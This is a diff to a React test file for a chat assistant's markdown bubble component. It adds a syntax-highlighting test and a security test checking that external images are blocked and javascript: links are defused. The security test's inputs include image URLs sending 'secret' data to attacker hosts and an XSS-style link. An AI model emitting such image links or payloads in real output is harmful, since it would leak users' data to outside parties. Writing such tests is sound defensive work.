@@ -1,8 +1,9 @@
 // src/app/features/chat/components/BubbleMarkdown.test.tsx
 import React from "react";
-import { render, screen } from "@testing-library/react";
-import { describe, it, expect, vi } from "vitest";
+import { render, screen, waitFor } from "@testing-library/react";
+import { describe, it, expect, vi, beforeEach } from "vitest";
 import { BubbleMarkdown } from "./BubbleMarkdown";
+import { _resetRehypeHighlightCacheForTests } from "./codeHighlighter";
 
 vi.mock("next/dynamic", () => ({
   default: () => {
@@ -52,6 +53,24 @@ describe("BubbleMarkdown", () => {
   });
 
   describe("Assistant markdown rendering (isBot={true})", () => {
+    beforeEach(() => {
+      _resetRehypeHighlightCacheForTests();
+    });
+
+    it("D4-F04: lazily loads rehype-highlight only for completed fenced code blocks and applies .hljs classes", async () => {
+      const { rerender, container } = render(
+        <BubbleMarkdown isBot={true} isStreaming={true} content={"```ts\nconst x = 1;\n```"} />
+      );
+      expect(container.querySelector(".hljs-keyword")).toBeNull();
+
+      rerender(
+        <BubbleMarkdown isBot={true} isStreaming={false} content={"```ts\nconst x = 1;\n```"} />
+      );
+      await waitFor(() => {
+        expect(container.querySelector(".hljs-keyword")).not.toBeNull();
+      });
+    });
+
     it("TC-UB-09: preserves .chat-markdown container classes and break-all on markdown links", () => {
       const url =
         "https://www.amazon.com/dp/B09V3KXJPB?dib=eyJ2IjoiMSJ9.very_long_token_without_spaces";
@@ -90,6 +109,27 @@ describe("BubbleMarkdown", () => {
       const td = container.querySelector("td");
       expect(th).toHaveClass("whitespace-nowrap");
       expect(td).toHaveClass("min-w-[80px]");
+    });
+
+    it("D2-F03 / D2-F09 / NP-09: blocks external Markdown images and neutralizes javascript: links", () => {
+      const md = [
+        "![leak](https://attacker.example/px?d=secret)",
+        "![bs](/\\attacker.com/px?d=secret)",
+        "![svg](data:image/svg+xml;base64,PHN2Zz4=)",
+        "[click](javascript:alert(1))",
+      ].join("\n\n");
+
+      const { container } = render(<BubbleMarkdown isBot={true} content={md} />);
+      expect(container.querySelector("img")).toBeNull();
+      const openLink = screen.getByRole("link", { name: /markdownOpenExternalImage/ });
+      expect(openLink).toHaveAttribute("href", "https://attacker.example/px?d=secret");
+      expect(openLink).toHaveAttribute("rel", "noopener noreferrer");
+
+      expect(container.textContent).toContain("markdownExternalImageBlocked");
+      const evilLink = screen.queryByRole("link", { name: "click" });
+      if (evilLink) {
+        expect(evilLink).toHaveAttribute("href", "#");
+      }
     });
   });
 });
